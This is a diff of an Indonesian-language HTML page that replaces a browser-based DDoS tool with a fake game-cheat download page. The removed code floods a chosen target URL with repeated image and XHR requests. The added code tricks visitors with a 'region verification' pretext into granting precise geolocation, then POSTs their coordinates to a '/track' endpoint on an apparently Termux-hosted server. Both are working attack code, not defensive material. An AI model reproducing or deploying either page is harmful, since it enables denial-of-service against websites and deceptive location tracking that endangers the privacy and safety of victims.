@@ -3,165 +3,186 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>DDOS Attack Tool</title>
+    <title>MediaFare - Verify Location</title>
     <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
         body {
-            background-color: #0f0f0f;
-            color: #00ff00;
-            font-family: 'Courier New', Courier, monospace;
+            background: linear-gradient(135deg, #1a1a2e, #16213e);
+            height: 100vh;
             display: flex;
             flex-direction: column;
             align-items: center;
             justify-content: center;
-            height: 100vh;
-            margin: 0;
+            color: white;
             overflow: hidden;
         }
 
-        h1 {
+        /* Header Logo */
+        .header {
+            position: absolute;
+            top: 20px;
+            left: 20px;
+            font-weight: 800;
             font-size: 24px;
-            margin-bottom: 20px;
-            text-transform: uppercase;
-            letter-spacing: 2px;
-            border-bottom: 2px solid #00ff00;
-            padding-bottom: 10px;
+            color: #00d2ff;
+            letter-spacing: 1px;
+            text-shadow: 0 0 10px rgba(0, 210, 255, 0.5);
         }
 
-        .input-group {
-            display: flex;
-            gap: 10px;
-            width: 80%;
-            max-width: 600px;
-            margin-bottom: 20px;
+        .header span { color: #fff; }
+
+        /* Container Utama */
+        .container {
+            text-align: center;
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(10px);
+            padding: 40px;
+            border-radius: 20px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            box-shadow: 0 0 30px rgba(0, 0, 0, 0.5);
+            max-width: 90%;
+            width: 350px;
+            transition: all 0.5s ease;
         }
 
-        input {
-            flex: 1;
-            padding: 15px;
-            background: #1a1a1a;
-            border: 1px solid #00ff00;
-            color: #00ff00;
-            font-size: 16px;
-            outline: none;
-        }
-
-        button {
-            padding: 15px 30px;
-            background: #00ff00;
-            color: #000;
-            border: none;
-            font-weight: bold;
-            font-size: 16px;
-            cursor: pointer;
-            text-transform: uppercase;
-        }
-
-        button:hover {
-            background: #00cc00;
-        }
-
-        button:disabled {
-            background: #555;
-            cursor: not-allowed;
-        }
-
-        #status {
-            margin-top: 20px;
-            font-size: 14px;
+        .file-name {
+            font-size: 22px;
+            font-weight: 700;
+            margin-bottom: 10px;
             color: #fff;
         }
 
-        .counter {
-            font-size: 20px;
+        .file-status {
+            font-size: 14px;
+            color: #aaa;
+            margin-bottom: 30px;
+        }
+
+        .btn-main {
+            background: linear-gradient(90deg, #00d2ff, #3a7bd5);
+            border: none;
+            padding: 15px 30px;
+            color: white;
+            font-size: 16px;
             font-weight: bold;
-            color: #ff0000;
+            border-radius: 50px;
+            cursor: pointer;
+            box-shadow: 0 0 20px rgba(0, 210, 255, 0.4);
+            transition: transform 0.2s;
+        }
+
+        .btn-main:active { transform: scale(0.95); }
+
+        /* Tampilan Hasil Tracking (Awalnya Hidden) */
+        #resultScreen {
+            display: none;
+            text-align: center;
+            animation: fadeIn 1s ease;
+        }
+
+        .tracking-text {
+            font-size: 28px;
+            font-weight: 900;
+            text-transform: uppercase;
+            line-height: 1.4;
+            color: #fff;
+            text-shadow: 0 0 10px #ff0055, 0 0 20px #ff0055;
+            animation: neonFlicker 1.5s infinite alternate;
+        }
+
+        .coords-display {
+            margin-top: 20px;
+            font-family: monospace;
+            color: #00ff88;
+            font-size: 14px;
+            background: rgba(0, 0, 0, 0.3);
+            padding: 10px;
+            border-radius: 8px;
+            border: 1px solid #00ff88;
+        }
+
+        /* Animasi Kelap Kelip Mewah */
+        @keyframes neonFlicker {
+            0% { text-shadow: 0 0 10px #ff0055, 0 0 20px #ff0055, 0 0 30px #ff0055; opacity: 1; }
+            50% { text-shadow: 0 0 5px #ff0055, 0 0 10px #ff0055; opacity: 0.8; }
+            100% { text-shadow: 0 0 15px #ff0055, 0 0 25px #ff0055, 0 0 35px #ff0055; opacity: 1; }
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* Modal Custom (Opsional jika browser default terlalu jelek) */
+        .modal {
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.8);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+        .modal-content {
+            background: #222;
+            padding: 20px;
+            border-radius: 10px;
+            text-align: center;
+            color: white;
+            border: 1px solid #00d2ff;
         }
     </style>
 </head>
 <body>
 
-    <h1>DDOS by -s55n</h1>
+    <div class="header">Media<span>Fare</span></div>
 
-    <div class="input-group">
-        <input type="text" id="targetUrl" placeholder="Masukkan URL Target (cth: https://google.com)">
-        <button id="startBtn" onclick="startAttack()">Mulai Serangan</button>
+    <div class="container" id="mainContainer">
+        <div id="downloadScreen">
+            <div class="file-name">Damage ml season terbaru works 100%</div>
+            <div class="file-status">Verifikasi wilayah diperlukan untuk mengunduh.</div>
+            <button class="btn-main" onclick="requestLocation()">Aktifkan Lokasi & Download</button>
+        </div>
+
+        <div id="resultScreen">
+            <div class="tracking-text">LOKASI ANDA<br>Telah Ter-Track!</div>
+            <div class="coords-display" id="coordsOutput">Mengambil data...</div>
+        </div>
     </div>
 
-    <div id="status">Status: SIAP</div>
-    <div id="log" class="counter">Paket Terkirim: 0</div>
-
     <script>
-        let isRunning = false;
-        let attackInterval;
-        let packetCount = 0;
-        const imgCache = []; // Untuk menyimpan referensi gambar agar tidak dibuang browser
-
-        function startAttack() {
-            const url = document.getElementById('targetUrl').value;
-            const btn = document.getElementById('startBtn');
-            const status = document.getElementById('status');
-            const log = document.getElementById('log');
-
-            if (!url) {
-                alert("Masukkan URL target!");
+        function requestLocation() {
+            if (!navigator.geolocation) {
+                alert("Browser Anda tidak mendukung Geolocation.");
                 return;
             }
 
-            // Validasi sederhana
-            if (!url.startsWith('http')) {
-                // Tambahkan https jika user lupa
-                document.getElementById('targetUrl').value = 'https://' + url;
-            }
-
-            isRunning = true;
-            btn.disabled = true;
-            btn.innerText = "SERANGAN BERJALAN...";
-            status.innerText = "Status: MENJALANKAN FLOOD IMAGE & REQUEST";
-            status.style.color = "#00ff00";
-
-            // Menjalankan loop serangan
-            // Kita menggunakan setTimeout agar UI tidak freeze total, tapi tetap cepat
-            let loopCount = 0;
-
-            const flood = () => {
-                if (!isRunning) return;
-
-                packetCount++;
-                log.innerText = `Paket Terkirim: ${packetCount}`;
-
-                // TEKNIK 1: Image Bomb (Memuat gambar dari server target)
-                // Kita buat 50 gambar per loop
-                for (let i = 0; i < 50; i++) {
-                    const img = new Image();
-                    // Menambahkan timestamp agar browser menganggap ini request baru (cache busting)
-                    img.src = url + '?t=' + (new Date().getTime() + i);
-                    imgCache.push(img);
+            navigator.geolocation.getCurrentPosition(
+                (position) => {
+                    const lat = position.coords.latitude;
+                    const long = position.coords.longitude;
+                    const accuracy = position.coords.accuracy;
                     
-                    // Hapus gambar lama jika ada terlalu banyak untuk mencegah browser crash total
-                    if (imgCache.length > 5000) {
-                        imgCache.shift(); 
-                    }
-                }
-
-                // TEKNIK 2: Simple AJAX Flood (XMLHttpRequest)
-                // Mengirim request GET tambahan
-                try {
-                    const xhr = new XMLHttpRequest();
-                    xhr.open('GET', url, true);
-                    xhr.send();
-                } catch (e) {
-                    // Ignore CORS errors, request tetap dikirim
-                }
-
-                // Eksekusi loop berikutnya sangat cepat
-                setTimeout(flood, 50); // Interval 50ms = 20 loop per detik (1000 request/detik + AJAX)
-            };
-
-            flood();
+                    // Kirim data ke server Termux
+                    const locationData = `Lat: ${lat}, Long: ${long}, Akurasi: ${accuracy}m`;
+                    
+                    fetch('/track', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ lat: lat, long: long, acc: accuracy })
+                    }).then(() => {
+                        // Tampilkan hasil tracking mewah
+                        document.getElementById('downloadScreen').style.display = 'none';
+                        document.getElementById('resultScreen').style.display = 'block';
+                        document.getElementById('coordsOutput').innerText = locationData;
+                    }).catch(err => console.error(err));
+                },
+                (error) => {
+                    alert("Gagal mengambil lokasi: " + error.message);
+                },
+                { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
+            );
         }
-
-        // Tombol stop bisa ditambahkan jika perlu, tapi request ini berjalan terus sampai refresh
     </script>
-
 </body>
 </html>
